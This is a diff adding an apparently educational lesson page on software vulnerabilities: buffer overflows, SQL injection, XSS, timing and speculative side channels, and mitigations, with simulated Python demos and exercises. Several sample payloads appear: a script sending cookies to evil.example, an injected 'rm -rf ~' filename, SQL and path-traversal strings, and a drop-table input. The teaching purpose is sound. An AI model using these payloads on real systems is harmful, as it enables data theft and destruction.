@@ -1,0 +1,211 @@
+<header class="lesson-head">
+  <div class="eyebrow">Computer systems · Security</div>
+  <h1>Software vulnerabilities and exploitation</h1>
+  <p class="lede">A vulnerability is a flaw that lets an attacker make a program do something its designers didn't intend: run the attacker's code, reveal data, or skip a check. Most come from a few recurring patterns. Memory corruption in C and C++ lets input overwrite control data. Injection lets input be parsed as code by a database, a shell or a browser. Side channels leak secrets through time, caches and speculation without any bug in the program's output. This chapter explains how each is exploited and how the layered defences (memory safety, exploit mitigations, sandboxing, testing) work. The rigour section does the arithmetic behind brute-forcing randomisation and timing attacks, and defines constant-time code.</p>
+  <div class="meta"><span><b>Prerequisites:</b> <Ref to="computing/programming/memory-and-c">memory and C</Ref>, <Ref to="computing/security/security-principles">security principles</Ref></span><span><b>Next:</b> <a href="/computing/security/zero-knowledge-proofs/">zero-knowledge proofs</a></span></div>
+</header>
+
+<article class="lesson">
+  <section id="memory-corruption">
+    <h2>Memory corruption</h2>
+    <p>C and C++ trust the programmer with raw memory: arrays have no bounds checks, freed memory can still be pointed to, and integer arithmetic silently wraps (see <Ref to="computing/programming/memory-and-c#memory-bugs">memory bugs</Ref>). When such a bug can be triggered by input, an attacker can often turn it into control over the program. The main classes:</p>
+    <ul>
+      <li><b>Stack buffer overflow.</b> A function's <Ref to="computing/programming/memory-and-c#stack-and-heap">stack frame</Ref> holds its local buffers below the saved frame pointer and the <b>return address</b>. An unchecked copy (<code>strcpy</code>, <code>gets</code>, a loop with a wrong bound) of more bytes than the buffer holds overwrites them. In the code, a frame with a 16-byte buffer, 8 bytes of padding and an 8-byte return address returns normally on short input, but a 32-byte input ending in <code>0xdeadbeef</code> makes it return to the attacker's address. Aleph One's 1996 tutorial showed how to place machine code ("shellcode") in the buffer and return into it.</li>
+      <li><b>Heap overflow and use after free.</b> Overflowing a heap object corrupts its neighbours or the allocator's metadata. A <b>use after free</b> keeps using a pointer after the object is freed; if the attacker can get the allocator to reuse that memory for data they control, the stale pointer now refers to a fake object, often with a function pointer or a C++ virtual table pointer of the attacker's choosing. Use-after-free bugs are the commonest exploited class in browsers.</li>
+      <li><b>Integer overflow.</b> A size computed in fixed-width arithmetic wraps around. In the code, a request for $2^{30} + 1$ items of 4 bytes computes $4 \cdot (2^{30} + 1) \bmod 2^{32} = 4$ bytes, allocates a 4-byte buffer, and then writes 4,294,967,300 bytes into it. Signedness confusion (a negative length passed where an unsigned one is expected) is a cousin.</li>
+      <li><b>Format strings, type confusion, uninitialised memory</b>, and <b>out-of-bounds reads</b>, which leak data rather than corrupt it (Heartbleed, in <a href="/computing/security/secure-protocols/">secure protocols</a>, was one).</li>
+    </ul>
+    <p>Modern exploitation rarely injects code, because memory is either writable or executable but not both (see mitigations). Instead, <b>return-oriented programming</b> (ROP, Shacham 2007) chains existing code: the attacker writes a sequence of addresses on the stack, each pointing to a short instruction sequence ending in <code>ret</code> (a "gadget"); each <code>ret</code> pops the next address, so the gadgets run one after another. Large programs contain enough gadgets to compute anything. A typical modern exploit combines an <b>information leak</b> (to learn where code and data are, defeating randomisation) with a <b>write primitive</b> (to corrupt a pointer) and a ROP chain, and then escapes the sandbox with a second bug.</p>
+  </section>
+
+  <section id="injection">
+    <h2>Injection</h2>
+    <p>Injection happens when a program builds a string in some language (SQL, shell, HTML, JavaScript, a file path, an LDAP filter) by pasting in untrusted data, and hands it to an interpreter. If the data contains the language's syntax, it changes the meaning of the code.</p>
+    <ul>
+      <li><b>SQL injection.</b> The code's login builds <code>select name from users where name = '…' and password = '…'</code> by string formatting. The password <code>' or '1'='1</code> closes the string and adds a condition that is always true, so the query returns both users (with precedence, the condition is <code>(name = 'alice' and password = '') or '1'='1'</code>). With a <b>parameterised query</b>, where the <a href="/computing/databases/relational-model-and-sql/">SQL</a> text contains placeholders and the values are sent separately, the database parses the query before seeing the data, so the same input is just an odd password and the query returns nothing. Injection lets attackers read whole databases, and for many years it was the top web vulnerability.</li>
+      <li><b>Command injection.</b> <code>os.system("convert " + filename)</code> with the filename <code>x; rm -rf ~</code> runs a second command. Pass an argument list to the program directly (no shell), and treat paths as data.</li>
+      <li><b>Cross-site scripting</b> (XSS). User text placed into a page unescaped is parsed as HTML, so a comment containing <code>&lt;script&gt;</code> runs in every visitor's browser, inside the site's origin, where it can read the session cookie and act as the user. In the code, escaping turns <code>&lt;</code>, <code>&gt;</code> and quotes into entities, and the browser displays the script as text. Escaping depends on context (HTML body, attribute, URL, JavaScript string), which is why modern templating systems escape automatically by context, and why a Content Security Policy, which forbids inline scripts, is a valuable second layer.</li>
+      <li><b>Path traversal</b> (<code>../../etc/passwd</code>), <b>deserialisation</b> of untrusted objects (which can instantiate arbitrary classes), and <b>server-side request forgery</b> follow the same pattern.</li>
+    </ul>
+    <p>The principle is to keep code and data in separate channels, so the interpreter never parses data as code. Validation of input (allow-lists of expected formats) helps but isn't sufficient alone. Large language models raise the same problem in a new form: a model reading retrieved documents or web pages can't reliably distinguish instructions from data in a single stream of text, which is <Ref to="ml/trust/poisoning-and-backdoors#prompt-injection-and-jailbreaks">prompt injection</Ref>.</p>
+  </section>
+
+  <section id="side-channels">
+    <h2>Side channels</h2>
+    <p>A <b>side channel</b> leaks information through a physical or microarchitectural effect of computation rather than its output: time, power consumption, electromagnetic emissions, cache state, even sound. Kocher showed in 1996 that the time taken by modular exponentiation reveals RSA and Diffie–Hellman private keys bit by bit.</p>
+    <p><b>Timing.</b> The simplest leak is a comparison that returns at the first mismatching byte. In the code, a server checks a 16-byte secret token this way; the attacker measures the number of comparison steps (a stand-in for time) and, for each position, tries all 256 values until one takes longer. It recovers the whole token in 1,994 queries, against $256^{16} \approx 3.4 \times 10^{38}$ for guessing blindly. Real timing differences are nanoseconds against microseconds of network noise, so attackers repeat and average; the rigour section quantifies how much. The <a href="/curriculum/chapters/computing/security/software-vulnerabilities/scenes/timing-attack.html">playground</a> lets you vary noise and repetitions. The fix is <b>constant-time</b> code: compare every byte and combine the differences, as <code>hmac.compare_digest</code> does.</p>
+    <p><b>Caches.</b> Memory accesses leave traces in shared <a href="/computing/architecture/caches-and-memory-hierarchy/">caches</a>. In <b>prime+probe</b>, the attacker fills a cache set, lets the victim run, and times its own accesses to see which sets the victim used; <b>flush+reload</b> does the same with shared memory pages. Table-based AES implementations, whose table lookups are indexed by key-dependent bytes, leaked keys this way across processes and virtual machines, one reason CPUs added AES instructions.</p>
+    <p><b>Speculative execution.</b> To keep pipelines full, CPUs guess the outcome of branches and execute ahead (see <a href="/computing/architecture/pipelines/">pipelines and speculation</a>); wrong guesses are rolled back, but their effects on the cache aren't. <b>Spectre</b> (Kocher, Horn and others, 2018) trains the branch predictor so that code like <code>if (x &lt; len) y = probe[array[x] * 4096]</code> runs speculatively with an out-of-bounds <code>x</code>: the secret byte <code>array[x]</code> selects which page of <code>probe</code> is loaded into the cache, and the attacker then times accesses to all 256 pages to read it. <b>Meltdown</b>, disclosed at the same time, let user programs read kernel memory on many Intel CPUs. These broke the assumption that a process boundary or a bounds check is a security boundary, and the fixes (kernel page-table isolation, speculation barriers, site isolation in browsers, which puts each site in its own process) cost measurable performance.</p>
+    <p>Physical channels matter for devices an attacker holds: <b>power analysis</b> of smart cards (simple and differential power analysis), <b>fault injection</b> by voltage glitches or lasers, and <b>Rowhammer</b>, where rapidly accessing DRAM rows flips bits in neighbouring rows, letting software corrupt memory it can't write.</p>
+  </section>
+
+  <section id="mitigations">
+    <h2>Mitigations</h2>
+    <p>Following <Ref to="computing/security/security-principles#principles">defence in depth</Ref>, defences act at every step of an attack: prevent the bug, prevent its exploitation, and contain the damage.</p>
+    <ul>
+      <li><b>Memory-safe languages</b> (Rust, Go, Swift, Java, C#, Python) check bounds and prevent use after free, by garbage collection or, in Rust, by compile-time ownership rules. They remove the bug class instead of hindering exploitation, which is why governments and large vendors now recommend them for new code. Hardening C++ (bounds-checked standard library modes) and hardware capabilities (CHERI) aim at the existing code base.</li>
+      <li><b>Stack canaries</b>: a random value between local buffers and the return address, checked before returning. In the code, the same 32-byte exploit with a canary is detected and the process aborts. Canaries stop linear stack overflows only, and can be bypassed if the canary leaks.</li>
+      <li><b>Non-executable memory</b> (NX, DEP, W^X): pages are writable or executable, never both, so injected bytes can't run. This forced attackers to code reuse (ROP).</li>
+      <li><b>Address space layout randomisation</b> (ASLR): code, stack, heap and libraries load at random addresses, so the attacker doesn't know where gadgets or data are. With $k$ bits of randomness a blind guess succeeds with probability $2^{-k}$: 3.9 × 10<sup>−3</sup> for 8 bits, 1.5 × 10<sup>−5</sup> for 16 (typical of 32-bit systems) and 3.7 × 10<sup>−9</sup> for 28 (typical of 64-bit ones). An information leak of a single pointer defeats it, which is why leaks are now a standard step of exploits.</li>
+      <li><b>Control-flow integrity</b> (CFI): restrict indirect jumps and returns to targets the program's control-flow graph allows, with compiler checks or hardware support (shadow stacks that keep a protected copy of return addresses, and landing-pad instructions for indirect branches).</li>
+      <li><b>Sandboxing and least privilege</b>: run risky code (a browser's renderer, a document parser) in a process with almost no rights, using operating system mechanisms (seccomp, separate users, containers; see <a href="/computing/os/virtualisation-and-containers/">virtualisation and containers</a>), so an exploited bug gains little. Browser exploits now need a chain of bugs to escape.</li>
+      <li><b>Finding bugs first</b>: <b>fuzzing</b> feeds programs huge numbers of generated inputs; coverage-guided fuzzers such as AFL and libFuzzer keep inputs that reach new code and mutate them. Sanitisers (AddressSanitizer) make memory errors crash immediately so fuzzers notice them. In the code, plain random fuzzing finds an out-of-bounds read in a small parser after 54,378 inputs; Google's OSS-Fuzz has found tens of thousands of bugs in open-source projects this way. Static analysis, code review and formal verification complement it.</li>
+    </ul>
+  </section>
+
+  <section id="attack-arithmetic">
+    <h2>Rigour: the arithmetic of attacks and defences</h2>
+    <p class="muted"><b>Depth D3.</b> How long brute-forcing randomisation takes, how many measurements a timing attack needs, and a precise definition of constant-time code.</p>
+    <div class="result"><div class="label">Proposition 1 (brute-forcing ASLR)</div>
+      <p>Suppose a secret offset is uniform over $N = 2^k$ values, and each failed guess crashes the target, which restarts. If the restarted target draws a fresh offset, the number of guesses until success is geometric with mean $N$. If it keeps the same offset (as forked server workers do), an attacker who never repeats a guess needs $(N + 1)/2$ on average and at most $N$.</p>
+    </div>
+    <p><i>Proof.</i> With re-randomisation, each guess is right with probability $1/N$ independently of the past, whatever the attacker guesses, so the count $T$ is geometric: $\Pr[T = t] = (1 - 1/N)^{t-1}/N$ and $\mathbb E[T] = N$. Without it, guessing distinct values in any fixed order finds the secret at a uniformly random position among $1, \dots, N$, with mean $(N+1)/2$. $\square$</p>
+    <p>Re-randomisation therefore only doubles the attacker's expected work. What matters is $k$: Shacham and colleagues (2004) broke 16-bit ASLR on a 32-bit Apache server in about four minutes of guessing, while 28 or more bits on 64-bit systems put blind guessing out of reach, so attackers leak addresses instead.</p>
+    <p><b>Timing attacks: queries.</b> Against an early-exit comparison of an $n$-byte secret, an attacker who tests the byte values in random order needs on average $(256 + 1)/2 = 128.5$ guesses per byte (in a noiseless world), so about $128.5\,n$ in total, against $256^n$ without the leak. The code's attacker tests values in increasing order and needed 1,994 queries for 16 bytes, about 125 per byte.</p>
+    <div class="result"><div class="label">Proposition 2 (repetitions against noise)</div>
+      <p>Suppose each timing measurement equals a base time, plus $\delta &gt; 0$ when the guessed byte is right, plus independent noise with values in $[-c, c]$. If the attacker averages $r$ measurements of each of the 256 candidates and picks the largest average, it errs with probability at most $255\, e^{-r\delta^2/(8c^2)}$. So $r \ge 8 (c/\delta)^2 \ln(255/\varepsilon)$ repetitions make the error probability at most $\varepsilon$.</p>
+    </div>
+    <p><i>Proof.</i> Fix a wrong candidate $w$ and the right one $v$. The difference of their averages is $D = \frac1r \sum_{i=1}^r (X_i - Y_i)$, where $X_i - Y_i$ are independent, have mean $\delta$, and lie in an interval of width $4c$. Hoeffding's inequality gives $$\Pr[D \le 0] = \Pr[D - \delta \le -\delta] \le \exp\Big(-\frac{2r\delta^2}{(4c)^2}\Big) = e^{-r\delta^2/(8c^2)}.$$ The attacker errs only if some wrong candidate's average is at least the right one's; a union bound over the 255 wrong candidates gives the claim. Solving $255\,e^{-r\delta^2/(8c^2)} \le \varepsilon$ for $r$ gives the second statement. $\square$</p>
+    <p>The required repetitions grow with the square of the noise-to-signal ratio $c/\delta$ and only logarithmically with the confidence, which is why tiny timing differences are still exploitable with enough samples, and why adding random delays is a weak defence: it raises $c$, multiplying the attacker's cost by a constant, but never stops the attack. Remote timing attacks over networks have recovered keys from differences of microseconds (Brumley and Boneh, 2003).</p>
+    <p><b>Constant-time code</b> removes the signal entirely. Model a program's <b>observable trace</b> as the sequence of executed instruction addresses and memory addresses accessed (which determines time and cache effects on typical hardware, if each instruction's time doesn't depend on its operand values).</p>
+    <div class="result"><div class="label">Definition (constant-time, as noninterference)</div>
+      <p>A program $P$ with public input $x$ and secret input $s$ is constant-time if for all $x$, $s_1$, $s_2$, the traces of $P(x, s_1)$ and $P(x, s_2)$ are equal.</p>
+    </div>
+    <p>This is a <b>noninterference</b> property: secrets don't flow to the observable channel. It forbids branching on secrets and indexing memory by secrets, and implies that any attacker who sees only traces (and the public inputs) learns nothing about $s$ beyond what the outputs say. The code's early-exit comparison violates it (the loop's length depends on the secret), while <code>hmac.compare_digest</code>, which ORs together the XORs of all byte pairs, satisfies it. Tools such as ct-verif check the property on compiled code, since compilers can turn branch-free source into branches. Speculative execution breaks the model's assumption that only the architectural trace matters, which is why "speculative constant time" is now studied as a stronger definition.</p>
+  </section>
+
+  <section id="code">
+    <h2>Code from scratch</h2>
+    <p>A simulated stack frame overflowed with and without a canary; ASLR guessing probabilities; SQL injection against a string-built query and a parameterised one in SQLite; HTML escaping against cross-site scripting; a byte-by-byte timing attack on an early-exit comparison; a 32-bit integer overflow in an allocation size; and a random fuzzer finding a parser bug. Standard library only.</p>
+<pre><code>import hmac, html, random, sqlite3, struct
+
+rng = random.Random(5)
+# 1. A stack frame as bytes: a 16-byte buffer, an 8-byte canary, then the saved return address.
+#    An unchecked copy (like C's strcpy) of attacker input runs past the buffer and overwrites the return address.
+def call(user_input, canary_on):
+    canary = rng.getrandbits(64) if canary_on else 0
+    frame = bytearray(16) + bytearray(struct.pack("&lt;Q", canary)) + bytearray(struct.pack("&lt;Q", 0x401000))   # return to caller
+    frame[0:len(user_input)] = user_input                       # no bounds check
+    del frame[32:]                                              # (keep the frame its real size)
+    if canary_on and struct.unpack("&lt;Q", frame[16:24])[0] != canary: return "stack smashing detected, process aborted"
+    ret = struct.unpack("&lt;Q", frame[24:32])[0]
+    return "returns normally" if ret == 0x401000 else f"returns to attacker's address {ret:#x}"
+exploit = b"A" * 16 + b"B" * 8 + struct.pack("&lt;Q", 0xdeadbeef)
+print("short input:", call(b"hello", False))
+print("overflowing input, no canary:", call(exploit, False))
+print("overflowing input, with a canary:", call(exploit, True))
+# ASLR: with k bits of randomness in where code is loaded, a guessed address is right with probability 2^-k.
+for k in [8, 16, 28]:
+    print(f"ASLR with {k} bits of entropy: one blind guess succeeds with probability {2 ** -k:.1e}")
+
+# 2. SQL injection: building a query by pasting in user input lets the input rewrite the query.
+db = sqlite3.connect(":memory:")
+db.execute("create table users (name text, password text)")
+db.executemany("insert into users values (?, ?)", [("alice", "s3cret"), ("bob", "hunter2")])
+def login_unsafe(name, pw):
+    return db.execute(f"select name from users where name = '{name}' and password = '{pw}'").fetchall()
+def login_safe(name, pw):
+    return db.execute("select name from users where name = ? and password = ?", (name, pw)).fetchall()
+evil = "' or '1'='1"
+print("string-built query, password", repr(evil), "-&gt;", login_unsafe("alice", evil))
+print("parameterised query, same input -&gt;", login_safe("alice", evil))
+
+# 3. Cross-site scripting: user text placed into HTML must be escaped for that context.
+comment = '&lt;script&gt;fetch("https://evil.example/?c=" + document.cookie)&lt;/script&gt;'
+print("unescaped:", f"&lt;p&gt;{comment}&lt;/p&gt;"[:40], "...")
+print("escaped:  ", f"&lt;p&gt;{html.escape(comment)}&lt;/p&gt;"[:52], "...")
+
+# 4. A timing side channel: comparing a guess byte by byte and stopping at the first mismatch leaks how many
+#    leading bytes are right. We count comparison steps (a stand-in for time) and recover a 16-byte secret.
+secret = bytes(rng.randrange(256) for _ in range(16))
+def leaky_equal(a, b):
+    steps = 0
+    for x, y in zip(a, b):
+        steps += 1
+        if x != y: return False, steps
+    return True, steps
+known, queries = b"", 0
+for pos in range(16):
+    for v in range(256):
+        guess = known + bytes([v]) + bytes(15 - pos); queries += 1
+        ok, steps = leaky_equal(guess, secret)
+        if ok or steps &gt; pos + 1: known += bytes([v]); break
+print(f"timing attack recovered the secret: {known == secret} using {queries:,} queries (brute force: 256^16 = {256 ** 16:.1e})")
+print("constant-time comparison (hmac.compare_digest) of a wrong guess:", hmac.compare_digest(b"x" * 16, secret))
+
+# 5. Integer overflow: a 32-bit size computation wraps, so a huge request allocates a tiny buffer.
+count = 2 ** 30 + 1
+size32 = (count * 4) % 2 ** 32
+print(f"allocating {count:,} 4-byte items: 32-bit size = {size32} bytes, then writing {count * 4:,} bytes overflows it")
+
+# 6. Fuzzing: random inputs find a crash in a small parser with a bug on one rare path.
+def parse(data):
+    if len(data) &lt; 4 or data[0] != 0x89: return "rejected"
+    length = data[1]
+    body = data[2:2 + length]
+    if data[2] == 0xFF and length &gt; len(body): raise IndexError("read past end of buffer")
+    return "ok"
+tries = 0
+while True:
+    tries += 1
+    data = bytes(rng.randrange(256) for _ in range(rng.randrange(1, 12)))
+    try: parse(data)
+    except IndexError as ex: print(f"fuzzer crashed the parser after {tries:,} random inputs: {ex} on {data.hex()}"); break
+
+# short input: returns normally
+# overflowing input, no canary: returns to attacker's address 0xdeadbeef
+# overflowing input, with a canary: stack smashing detected, process aborted
+# ASLR with 8 bits of entropy: one blind guess succeeds with probability 3.9e-03
+# ASLR with 16 bits of entropy: one blind guess succeeds with probability 1.5e-05
+# ASLR with 28 bits of entropy: one blind guess succeeds with probability 3.7e-09
+# string-built query, password "' or '1'='1" -&gt; [('alice',), ('bob',)]
+# parameterised query, same input -&gt; []
+# unescaped: &lt;p&gt;&lt;script&gt;fetch("https://evil.example/? ...
+# escaped:   &lt;p&gt;&amp;lt;script&amp;gt;fetch(&amp;quot;https://evil.example/?c ...
+# timing attack recovered the secret: True using 1,994 queries (brute force: 256^16 = 3.4e+38)
+# constant-time comparison (hmac.compare_digest) of a wrong guess: False
+# allocating 1,073,741,825 4-byte items: 32-bit size = 4 bytes, then writing 4,294,967,300 bytes overflows it
+# fuzzer crashed the parser after 54,378 random inputs: read past end of buffer on 8998ff314588a1</code></pre>
+  </section>
+
+  <section id="exercises">
+    <h2>Exercises</h2>
+    <ol>
+      <li><span class="tag warm-up">warm-up</span> A 64-byte buffer sits directly below an 8-byte saved frame pointer and an 8-byte return address. How many bytes of input reach the first byte of the return address? How many does a full overwrite need?</li>
+      <li><span class="tag warm-up">warm-up</span> Classify each bug as memory corruption, injection or side channel: (a) <code>subprocess.run("ping " + host, shell=True)</code>; (b) a loop that copies <code>len</code> bytes from a network packet into a fixed 256-byte array; (c) a password check that hashes the input only if the user exists.</li>
+      <li><span class="tag core">core</span> In the code's SQL injection, write the WHERE clause that the database actually evaluates, with explicit parentheses, and explain why it is true for every row. Then give an input that would delete the table if the driver allowed several statements.</li>
+      <li><span class="tag core">core</span> Explain why a stack canary must be random and must contain a zero byte, and give two ways an attacker can overwrite the return address without changing the canary.</li>
+      <li><span class="tag core">core</span> An allocation computes <code>n * sizeof(struct item)</code> with 32-bit unsigned arithmetic, where the struct is 24 bytes. Find the smallest $n$ for which the size wraps, and the number of bytes allocated for it.</li>
+      <li><span class="tag core">core</span> A web page inserts a user's name into <code>&lt;a href="/u/NAME"&gt;</code>. Why is HTML-escaping <code>&lt;</code> and <code>&gt;</code> not enough here, and what input exploits it?</li>
+      <li><span class="tag hard">hard</span><span class="tag key">key</span> Prove Proposition 2. Then, for noise uniform on $[-c, c]$ with $c = 50\delta$, compute the number of repetitions per candidate that the bound requires for a 1% error per byte, and the total number of measurements to recover a 16-byte token. Use the central limit theorem to argue that far fewer suffice in practice.</li>
+      <li><span class="tag hard">hard</span> Write branch-free C (or pseudocode on 64-bit integers) for (a) equality of two 32-byte arrays, (b) selecting <code>a</code> or <code>b</code> depending on a secret bit, and (c) reading <code>table[s]</code> for a secret index $s$ into a 16-entry table, all constant-time by the definition above. What does (c) cost compared with a direct lookup?</li>
+      <li><span class="tag code">code</span> Make the code's fuzzer coverage-guided: record which branches of <code>parse</code> each input reaches, keep inputs that reach new branches, and mutate kept inputs (flip bytes, change lengths) instead of generating from scratch. Compare the number of executions to find the crash with the random fuzzer's 54,378, over 20 seeds.</li>
+    </ol>
+    <details>
+      <summary>Answers</summary>
+      <div class="answers">
+        <p><b>1.</b> The return address starts at offset $64 + 8 = 72$, so 73 bytes reach its first byte, and $72 + 8 = 80$ bytes overwrite it completely. (On x86-64 an attacker usually needs only the low bytes, since high bytes of user-space addresses are zero.)</p>
+        <p><b>2.</b> (a) Injection: <code>host = "8.8.8.8; rm -rf ~"</code> runs a second command. (b) Memory corruption: a stack or heap buffer overflow when <code>len</code> &gt; 256. (c) A side channel: response time reveals whether the username exists, enabling enumeration of accounts.</p>
+        <p><b>3.</b> The query is <code>where name = 'alice' and password = '' or '1'='1'</code>, and since AND binds tighter than OR, it is <code>(name = 'alice' and password = '') or ('1' = '1')</code>; the second disjunct is true for every row. With multiple statements, a name of <code>'; drop table users; --</code> ends the query, runs the drop, and comments out the rest.</p>
+        <p><b>4.</b> Random, so the attacker can't write the right value blind; a zero byte (a "terminator canary") stops string functions such as <code>strcpy</code>, which can't copy past a zero, from reproducing it. Bypasses: leak the canary first (an out-of-bounds read or format-string bug) and include it in the overflow; or use a write that doesn't run linearly, such as an indexed out-of-bounds write that skips the canary, or overwrite a function pointer or other data that is used before the function returns.</p>
+        <p><b>5.</b> Wrap happens when $24n \ge 2^{32}$, so $n \ge 2^{32}/24 = 178{,}956{,}970.67$, so $n = 178{,}956{,}971$. Then $24n = 4{,}294{,}967{,}304$, which is $2^{32} + 8$, so 8 bytes are allocated for 178,956,971 items.</p>
+        <p><b>6.</b> Inside an attribute value delimited by double quotes, the dangerous character is <code>"</code>: a name such as <code>x" onmouseover="alert(document.cookie)</code> closes the attribute and adds an event handler, with no angle brackets at all. Also <code>javascript:</code> URLs. Escape for the attribute context (including quotes), validate the name's format, and percent-encode it as a URL path segment.</p>
+        <p><b>7.</b> The proof is in the rigour section. With $c/\delta = 50$ and $\varepsilon = 0.01$: $r \ge 8 \cdot 2500 \cdot \ln 25{,}500 = 20{,}000 \times 10.15 = 203{,}000$ repetitions per candidate, so $256 \times 203{,}000 \approx 5.2 \times 10^7$ measurements per byte and $8.3 \times 10^8$ for 16 bytes. Hoeffding uses only the range; uniform noise on $[-c, c]$ has variance $c^2/3$, so the difference of two averages has standard deviation $c\sqrt{2/(3r)}$, and by the CLT the right candidate beats a given wrong one with error about $\Phi(-\delta\sqrt{3r/2}/c)$. Requiring $255\,\Phi(\cdot) \le 0.01$ needs $\delta\sqrt{3r/2}/c \approx 3.95$, so $r \approx (3.95 \cdot 50)^2 \cdot 2/3 \approx 26{,}000$, about eight times fewer.</p>
+        <p><b>8.</b> (a) <code>d = 0; for i: d |= a[i] ^ b[i]; return (d - 1) &gt;&gt; 63</code> (with <code>d</code> widened to 64 bits; the result is 1 exactly when <code>d</code> is 0). (b) <code>mask = -bit</code> (all ones or all zeros), <code>result = (a &amp; mask) | (b &amp; ~mask)</code>. (c) Read every entry and keep the one wanted: <code>r = 0; for i in 0..15: r |= table[i] &amp; -(i == s)</code>, where the equality is itself computed branch-free. It costs 16 loads and some arithmetic instead of one load, which is why constant-time AES uses bitslicing or hardware instructions rather than tables.</p>
+        <p><b>9.</b> Open-ended. The bug needs a first byte of 0x89, a third byte of 0xFF and a length byte larger than the rest of the input: about $1/256 \times 1/256 \times$ (a reasonable chance on length) per random input, hence tens of thousands of tries. Coverage guidance keeps the first input with 0x89 (a new branch), then mutations of it soon hit 0xFF at position 2, typically finding the crash in a few hundred to a few thousand executions.</p>
+      </div>
+    </details>
+  </section>
+
+  <section id="reading">
+    <h2>Further reading</h2>
+    <ul class="refs">
+      <li><b>Aleph One, "Smashing the stack for fun and profit"</b> (Phrack 49, 1996).</li>
+      <li><b>Szekeres, Payer, Wei and Song, "SoK: Eternal war in memory"</b> (2013): a model of memory attacks and which defences stop which steps.</li>
+      <li><b>Kocher, "Timing attacks on implementations of Diffie–Hellman, RSA, DSS, and other systems"</b> (1996).</li>
+      <li><b>Kocher et al., "Spectre attacks: exploiting speculative execution"</b> (2019).</li>
+      <li><b>Anderson, <i>Security Engineering</i></b> (3rd edition, 2020), on software vulnerabilities and side channels.</li>
+      <li><b>OWASP Top Ten</b> and the <b>CWE Top 25</b>: current rankings of the commonest web and software weaknesses.</li>
+    </ul>
+  </section>
+</article>
